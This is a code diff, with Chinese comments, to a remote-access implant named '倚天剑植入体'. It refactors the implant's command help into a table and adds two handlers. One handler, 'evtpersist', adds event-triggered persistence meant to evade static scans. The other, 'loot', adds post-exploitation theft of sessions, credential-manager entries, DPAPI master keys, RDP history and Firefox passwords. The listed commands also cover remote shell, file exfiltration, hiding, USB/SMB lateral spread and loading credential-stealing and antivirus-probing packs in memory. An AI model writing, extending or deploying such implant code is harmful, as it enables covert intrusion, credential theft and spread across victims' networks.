@@ -62,64 +62,122 @@ CHUNK = 48 * 1024
 # 笔记本休眠唤醒后 NAT 表项已被回收，对端收不到也发不出，本端 recv 永远阻塞）。
 READ_TIMEOUT = 180
 
-HELP_TEXT = """倚天剑植入体 · 命令参考
-============================================================
-侦察
-  sysinfo                     主机/用户/网络/Python 版本
-  ps                          进程列表
-  env                         环境变量
-  ls    path=<目录>           列目录
-  cat   path=<文件>           读文件
-  download path=<文件>        下载到 loot
-  grab  patterns=<glob>       按通配符批量打包成 zip 并回传
-        [root=<目录>]         默认当前目录；分号分隔多个模式
-        [max_mb=50] [depth=6] 体积上限与递归深度
-  screenshot                  截屏（需 PIL）
-文件操作
-  cd    path=<目录>           切换工作目录
-  mkdir path=<目录>           建目录
-  rm    path=<路径>           删除文件/目录
-  upload path=<目标> data=<..> 上传文件
-命令执行
-  shell cmd="<命令行>"         执行系统命令（流式回传）
-                              可加 timeout=<秒>
-驻留与隐蔽
-  persist method=<方式>       安装持久化
-        auto | run | run_hklm | startup | schtask | service
-        | cron | systemd | launchagent
-  unpersist                   清除所有持久化痕迹
-  hide  dir=<目录>             迁移到隐藏目录，加 hidden+system 属性，
-                              自动重装持久化并删除原文件
-  packinfo                    查看加壳/构建信息
-传播
-  spread mode=lan             扫描本机 /24 网段存活主机与开放端口
-  spread mode=usb             启动 U 盘插入监控，自动投放副本
-  spread mode=smb host=<IP> user=<用户> pass=<密码>
-                              凭据复用 + 远程计划任务（需已有凭据）
-控制
-  sleep sleep=<秒> jitter=<百分比>
-  socks_open                  开转发流（由 stream 消息驱动）
-  kill                        结束进程（保留持久化）
-  selfdestruct                自毁：清持久化 + 删自身 + 退出
-能力扩展（基础版只带上面这些，其余功能运行时加载）
-  packs                       列出已加载的能力包
-  extend action=list          同上
-  extend action=load name=<包名>
-                              加载能力包，注入新命令（内存中，不落盘）
-  extend action=unload name=<包名>
-                              卸载能力包，移除对应命令
-============================================================
-提示：参数一律用 key=value 形式，多参数空格分隔。
-能力包（服务端 extend 命令可自动下发）：
-  net     端口扫描 / ARP / netstat / 路由表
-  cred    WiFi 密码 / cmdkey / 浏览器 Login Data
-  av      杀软列表 / 防火墙 / Defender 排除项
-  ui      消息框 / 打开 URL / 更换壁纸
-  spread  局域网扫描 / U 盘监控 / SMB 横向
-  reg     注册表读写删
-  collect 情报收集（主机/软件/自启动/服务/USB 历史/凭据线索）
-============================================================
-"""
+# 命令说明表。原来是整块静态字符串，`help <命令>` 只能按行做子串匹配，
+# 想查一个命令得从几十行里翻。改成表之后一处定义两处用：
+#   help          按分组渲染全量
+#   help persist  只取那一条
+# 字段: (分组, 用法, 说明, 例子)
+CMD_HELP = [
+    ("侦察", "sysinfo", "sysinfo", "主机名 / 用户 / 系统 / 网卡 / Python 版本", "sysinfo"),
+    ("侦察", "ps", "ps", "进程列表", "ps"),
+    ("侦察", "env", "env", "环境变量全量导出", "env"),
+    ("侦察", "ls", "ls [path=<目录>]", "列目录", "ls C:\\Users"),
+    ("侦察", "cat", "cat <文件>", "读文件", "cat C:\\Windows\\win.ini"),
+    ("侦察", "download", "download <文件>", "把目标机文件拉回 loot", "download C:\\1.docx"),
+    ("侦察", "grab", "grab patterns=<glob> [root=] [max_mb=50] [depth=6]",
+     "按通配符批量打包成 zip 回传，分号分隔多个模式",
+     "grab patterns=*.docx;*.xlsx root=C:\\Users"),
+    ("侦察", "screenshot", "screenshot", "截屏（需 PIL）", "screenshot"),
+
+    ("凭据", "loot", "loot [what=all|session|cred|dpapi|rdp|firefox] [session=] [dest=] [show=true]",
+     "后渗透打包：会话劫持 / 凭据管理器 / DPAPI 主密钥 / RDP 历史 / Firefox 密码",
+     "loot what=cred"),
+
+    ("文件", "cd", "cd <目录>", "切换工作目录", "cd C:\\Windows\\Temp"),
+    ("文件", "mkdir", "mkdir <目录>", "建目录", "mkdir C:\\ProgramData\\Logs"),
+    ("文件", "rm", "rm <路径>", "删除文件或目录", "rm C:\\Windows\\Temp\\a.exe"),
+    ("文件", "upload", "upload path=<目标> data=<base64>", "上传文件", "upload path=C:\\1.txt data=aGk="),
+
+    ("执行", "shell", 'shell cmd="<命令行>" [timeout=]', "执行系统命令，输出流式回传",
+     "shell whoami /all"),
+
+    ("驻留与隐蔽", "persist", "persist method=<方式>",
+     "装持久化：auto|run|run_hklm|startup|schtask|service|cron|systemd|launchagent",
+     "persist auto"),
+    ("驻留与隐蔽", "evtpersist",
+     "evtpersist [action=add|del|list] [trigger=boot|logon|power|net|usb|rdp|process|all]",
+     "事件触发驻留：等系统事件发生才拉起，不定时轮询，静态扫描看不到周期任务",
+     "evtpersist add trigger=process"),
+    ("驻留与隐蔽", "unpersist", "unpersist", "清除所有持久化痕迹", "unpersist"),
+    ("驻留与隐蔽", "hide", "hide [dir=<目录>]",
+     "迁移到隐藏目录，加 hidden+system 属性，重装持久化并删原文件", "hide"),
+    ("驻留与隐蔽", "packinfo", "packinfo", "查看加壳 / 构建信息", "packinfo"),
+
+    ("传播", "spread", "spread mode=lan|usb|smb [host=] [user=] [pass=]",
+     "lan 扫本机 /24；usb 监控 U 盘插入自动投放；smb 凭据复用横向", "spread lan"),
+
+    ("控制", "sleep", "sleep sleep=<秒> jitter=<百分比>", "查看 / 调整心跳间隔", "sleep 30 40"),
+    ("控制", "socks_open", "socks_open", "开转发流（由 stream 消息驱动）", "socks_open"),
+    ("控制", "kill", "kill", "结束进程（保留持久化）", "kill"),
+    ("控制", "selfdestruct", "selfdestruct", "自毁：清持久化 + 删自身 + 退出", "selfdestruct"),
+
+    ("能力扩展", "packs", "packs", "列出已加载的能力包", "packs"),
+    ("能力扩展", "extend", "extend action=list|load|unload name=<包名>",
+     "运行时加载能力包，注入新命令（内存中，不落盘）", "extend action=list"),
+]
+
+# 能力包清单：基础版不带，extend 按需下发
+PACK_DESC = [
+    ("net", "端口扫描 / ARP / netstat / 路由表"),
+    ("cred", "WiFi 密码 / cmdkey / 浏览器 Login Data"),
+    ("av", "杀软列表 / 防火墙 / Defender 排除项"),
+    ("ui", "消息框 / 打开 URL / 更换壁纸"),
+    ("spread", "局域网扫描 / U 盘监控 / SMB 横向"),
+    ("reg", "注册表读写删"),
+    ("collect", "情报收集（主机/软件/自启动/服务/USB 历史/凭据线索）"),
+]
+
+
+def _render_help(topic=""):
+    """把 CMD_HELP 渲染成文本。topic 非空时只返回那一条。"""
+    topic = (topic or "").strip().lower()
+    if topic:
+        hit = [r for r in CMD_HELP if r[1] == topic]
+        if not hit:
+            # 精确没中，退一步做前缀/子串匹配，`help pers` 也能给结果
+            hit = [r for r in CMD_HELP if r[1].startswith(topic)]
+        if not hit:
+            hit = [r for r in CMD_HELP if topic in r[1] or topic in r[3].lower()]
+        if not hit:
+            names = ", ".join(r[1] for r in CMD_HELP)
+            return "没有 %r 这条命令。\n全部命令: %s\n" % (topic, names)
+        out = []
+        for g, name, usage, desc, ex in hit:
+            out.append("%s  [%s]" % (name, g))
+            out.append("  用法  %s" % usage)
+            out.append("  说明  %s" % desc)
+            if ex:
+                out.append("  例子  %s" % ex)
+            out.append("")
+        return "\n".join(out)
+
+    lines = ["倚天剑植入体 · 命令参考",
+             "=" * 60,
+             "参数一律 key=value，多参数空格分隔；位置参数可直接写。",
+             "help <命令> 只看那一条。", ""]
+    seen = []
+    for g, name, usage, desc, ex in CMD_HELP:
+        if g not in seen:
+            if seen:
+                lines.append("")
+            lines.append("-- %s %s" % (g, "-" * max(0, 54 - len(g) * 2)))
+            seen.append(g)
+        # 用法短就同一行，长了换行缩进：长参数说明挤在一行会看不清
+        if len(usage) <= 28:
+            lines.append("  %-29s %s" % (usage, desc))
+        else:
+            lines.append("  %s" % usage)
+            lines.append("  %-29s %s" % ("", desc))
+    lines.append("")
+    lines.append("-" * 60)
+    lines.append("能力包（基础版不带，extend 按需下发，内存加载不落盘）：")
+    for n, d in PACK_DESC:
+        lines.append("  %-8s %s" % (n, d))
+    lines.append("=" * 60)
+    return "\n".join(lines) + "\n"
+
+
+HELP_TEXT = _render_help()
 
 
 # ============================================================ 传输基类 ====
@@ -798,15 +856,7 @@ class Executor:
     # ------------------------------------------------------------- 控制 --
     def _cmd_help(self, args, emit):
         topic = (args.get("topic") or "").strip()
-        if not topic:
-            emit(HELP_TEXT.encode(), eof=True)
-            return
-        lines = [l for l in HELP_TEXT.splitlines()
-                 if topic in l or (l.strip() and l.strip().split()[0] == topic)]
-        if not lines:
-            emit(("没有与 %r 匹配的命令\n" % topic).encode(), eof=True, status=3)
-            return
-        emit(("\n".join(lines) + "\n").encode(), eof=True)
+        emit(_render_help(topic).encode(), eof=True)
 
     def _cmd_sleep(self, args, emit):
         emit(json.dumps({"sleep": args.get("sleep", 5),
@@ -832,6 +882,19 @@ class Executor:
         except Exception as exc:
             emit(("持久化失败: %s" % exc).encode(), eof=True, status=3)
 
+    def _cmd_evtpersist(self, args, emit):
+        # action=add|del|list，trigger=boot|logon|power|net|usb|rdp|process|all
+        try:
+            msg, ok = ops.evt_persist(
+                action=(args.get("action") or "list").lower(),
+                trigger=(args.get("trigger") or "").lower(),
+                cmdline=args.get("path") or None,
+                ru=args.get("ru") or None,
+            )
+            emit((msg + "\n").encode(), eof=True, status=0 if ok else 3)
+        except Exception as exc:
+            emit(("事件驻留失败: %s" % exc).encode(), eof=True, status=3)
+
     def _cmd_unpersist(self, args, emit):
         try:
             done, failed = ops.unpersist()
@@ -853,6 +916,21 @@ class Executor:
                  eof=True)
         except Exception as exc:
             emit(("隐藏失败: %s" % exc).encode(), eof=True, status=3)
+
+    def _cmd_loot(self, args, emit):
+        # what=all|session|cred|dpapi|rdp|firefox
+        try:
+            import post
+            msg = post.loot(
+                what=(args.get("what") or "all"),
+                session=args.get("session") or 0,
+                dest=args.get("dest") or 0,
+                show=(args.get("show") or "").lower() in ("1", "true", "yes"),
+            )
+            emit(msg.encode(), eof=True)
+        except Exception as exc:
+            emit(("后渗透失败: %s: %s" % (type(exc).__name__, exc)).encode(),
+                 eof=True, status=3)
 
     def _cmd_packinfo(self, args, emit):
         exe, self_path = ops._self_paths()
